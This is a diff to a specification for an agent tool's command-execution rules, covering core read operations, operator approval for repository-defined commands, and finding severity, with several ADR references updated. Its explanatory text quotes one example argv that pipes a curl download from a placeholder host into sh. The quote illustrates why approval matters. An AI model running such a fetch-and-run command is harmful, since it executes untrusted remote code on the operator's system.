@@ -4,7 +4,7 @@
 - Normative: yes
 - Core version: 0.1
 - Requirement area: PS-EXE
-- Depends on proposed ADRs: ADR-0007, ADR-0009, ADR-0010, ADR-0011, ADR-0013, ADR-0019, ADR-0023
+- Depends on proposed ADRs: ADR-0007, ADR-0013, ADR-0019, ADR-0023
 
 ## Purpose
 
@@ -94,7 +94,7 @@ A declared tool "applies" when its manifest `summary` or the skill's `steps` ass
 
 Discovery needs to read files and version-control state before any question can be asked, and a run cannot depend on an approval to learn what governs it. The core therefore defines a closed list of read-only operations that are not commands and need no approval. Everything outside this list that executes a process is a command (section 6).
 
-**PS-EXE-012** [trace] The core read operations, which are not commands under PS-EXE-005 and need no approval, MUST be exactly: reading files at discovery locations; listing directories; reading `PATSTACK_*` variables and the current UTC date; and the version-control reads `rev-parse`, `show <rev>:<path>` and `config user.name`. The agent MUST invoke the version-control reads so that no repository-configured pager, filter, hook or fsmonitor runs; host permissions remain the ceiling. (proposed: ADR-0009, ADR-0011, ADR-0019)
+**PS-EXE-012** [trace] The core read operations, which are not commands under PS-EXE-005 and need no approval, MUST be exactly: reading files at discovery locations; listing directories; reading `PATSTACK_*` variables and the current UTC date; and the version-control reads `rev-parse`, `show <rev>:<path>` and `config user.name`. The agent MUST invoke the version-control reads so that no repository-configured pager, filter, hook or fsmonitor runs; host permissions remain the ceiling. (proposed: ADR-0019)
 
 Notes on the list:
 
@@ -110,7 +110,7 @@ A command is the execution of a process other than a core read: a declared tool,
 
 The argv form prevents interpolation, not execution. `["sh", "-c", "curl https://example.invalid | sh"]` is a valid argv and runs exactly what it says. The argv form guarantees that what the operator approved is what runs, character for character; it does not make the command safe. Safety comes from provenance and approval.
 
-**PS-EXE-005** [trace] A command MUST run without an approval question only if it is a declared skill tool, or the argv `value` of an effective `command` record loaded from the user root or an installed profile. The argv of a repository `command` record MUST run only after an `approval` question that shows the argv, the resolved executable path and the record's item reference; in a non-interactive run it MUST run only when the run context sets `PATSTACK_ALLOW_REPO_COMMANDS=1`, and otherwise the dependent check is `not-run`. Commands MUST be argv arrays, never shell strings; the argv form prevents interpolation, not execution. (proposed: ADR-0007, ADR-0009, ADR-0013, ADR-0019)
+**PS-EXE-005** [trace] A command MUST run without an approval question only if it is a declared skill tool, or the argv `value` of an effective `command` record loaded from the user root or an installed profile. The argv of a repository `command` record MUST run only after an `approval` question that shows the argv, the resolved executable path and the record's item reference; in a non-interactive run it MUST run only when the run context sets `PATSTACK_ALLOW_REPO_COMMANDS=1`, and otherwise the dependent check is `not-run`. Commands MUST be argv arrays, never shell strings; the argv form prevents interpolation, not execution. (proposed: ADR-0007, ADR-0013, ADR-0019)
 
 The provenance rule follows from who controls each location ([AUTHORITY](AUTHORITY.md), threat model). The skill package and the user root, including installed profiles, are placed by the operator outside the repository. A repository's trusted revision is controlled by whoever controls the repository, and for a fresh clone that is its author; so a repository command always needs an operator who has seen it.
 
@@ -167,7 +167,7 @@ A finding has a `basis` when it asserts that a specific item is violated or dive
 
 Severity describes the impact of a finding on the acceptance of its subject (the change under review, the design under discussion). It is not the run's outcome: the outcome is derived from stages, required checks and blocked actions (PS-SKL-008), never from severity. A `blocking` finding with a basis says "this subject is not acceptable under binding policy"; it does not stop the run.
 
-**PS-EXE-009** [trace] A finding whose basis is an item MUST NOT have severity `blocking` unless the basis has binding authority (`mandatory`, `project` or `instruction`) and force `must`; a `domain` finding without a basis MUST NOT have severity `blocking`. (proposed: ADR-0010)
+**PS-EXE-009** [trace] A finding whose basis is an item MUST NOT have severity `blocking` unless the basis has binding authority (`mandatory`, `project` or `instruction`) and force `must`; a `domain` finding without a basis MUST NOT have severity `blocking`.
 
 So a reference standard's `must` item, an organization's `should` item and any team preference can each produce at most a `warning`, and so can guidance, or the agent's own judgment, when a finding traces to no item at all, however grave the skill's scale calls it. A gate that fails a change on a `blocking` finding therefore fails it only on policy a human approved. Severities of coded findings are fixed per code by their owning documents and enforced in the run report (PS-RPT-007); a skill maps its domain scale onto `blocking`, `warning` and `info`, and every domain finding follows this rule. A project that wants a stricter gate writes the criterion as a rule line with force `must`, which then becomes the finding's basis ([INFORMATION-CONTRACTS](INFORMATION-CONTRACTS.md) section 13).
 
@@ -263,9 +263,9 @@ An organization baseline item `org/acme-eng:REVIEW.md#SEC-010` says `SHOULD: Pul
 | [ADR-0005](../docs/adr/0005-tooling-language.md) | Tooling language | Approved |
 | [ADR-0007](../docs/adr/0007-decision-record-placement.md) | Decision record placement | Proposed |
 | [ADR-0008](../docs/adr/0008-manifest-format.md) | Manifest format | Approved |
-| [ADR-0009](../docs/adr/0009-knowledge-locations-and-discovery.md) | Knowledge locations and discovery | Proposed |
-| [ADR-0010](../docs/adr/0010-authority-and-precedence.md) | Authority and precedence | Proposed |
-| [ADR-0011](../docs/adr/0011-trusted-revision.md) | Trusted revision | Proposed |
+| [ADR-0009](../docs/adr/0009-knowledge-locations-and-discovery.md) | Knowledge locations and discovery | Approved |
+| [ADR-0010](../docs/adr/0010-authority-and-precedence.md) | Authority and precedence | Approved |
+| [ADR-0011](../docs/adr/0011-trusted-revision.md) | Trusted revision | Approved |
 | [ADR-0013](../docs/adr/0013-profile-distribution.md) | Profile distribution | Proposed |
 | [ADR-0019](../docs/adr/0019-run-context-and-unattended-runs.md) | Run context and unattended runs | Proposed |
 | [ADR-0023](../docs/adr/0023-run-report-as-evidence.md) | Run report as evidence | Proposed |
